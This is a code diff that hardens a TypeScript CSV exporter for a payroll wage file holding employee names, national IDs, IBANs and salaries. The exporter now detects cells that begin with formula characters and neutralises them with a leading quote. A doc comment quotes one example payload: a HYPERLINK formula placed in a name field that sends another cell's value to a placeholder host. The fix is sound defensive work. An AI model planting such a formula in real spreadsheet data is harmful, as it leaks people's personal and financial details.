@@ -144,8 +144,32 @@ const BASE_COLUMNS: ReadonlyArray<{ key: keyof WpsRow; label: string }> = [
 // Kept exported for tests/backward reference.
 export const WPS_COLUMNS = BASE_COLUMNS;
 
+/**
+ * A cell whose text starts with one of these is evaluated as a FORMULA by Excel,
+ * LibreOffice and Google Sheets when the CSV is opened (CWE-1236).
+ * Numbers never start with one, so money and IBAN columns are unaffected.
+ */
+const FORMULA_TRIGGER = /^[=+\-@\t\r]/u;
+
+/**
+ * Serialises one CSV cell.
+ *
+ * Two separate concerns, both required:
+ *  1. Structural escaping — quotes, commas, newlines — so a value cannot inject
+ *     extra columns or rows.
+ *  2. Formula neutralisation — a leading = + - @ TAB or CR is prefixed with a
+ *     single quote, the standard neutraliser that spreadsheets strip on render.
+ *
+ * (2) matters here specifically: this file builds the WPS/Mudad wage file, which
+ * carries employee names, national IDs, IBANs and net salaries, and which finance
+ * staff open in Excel before uploading it to the bank/government portal. An
+ * employee name such as `=HYPERLINK("http://x?d="&C2,"y")` would otherwise
+ * evaluate on their machine. Names are user-supplied and can also arrive through
+ * the Arabic employee Excel import, so they are not trustworthy input.
+ */
 const csvCell = (value: string | number): string => {
-  const s = String(value ?? '');
+  let s = String(value ?? '');
+  if (FORMULA_TRIGGER.test(s)) s = `'${s}`;
   return /[",\r\n]/u.test(s) ? `"${s.replaceAll('"', '""')}"` : s;
 };
 
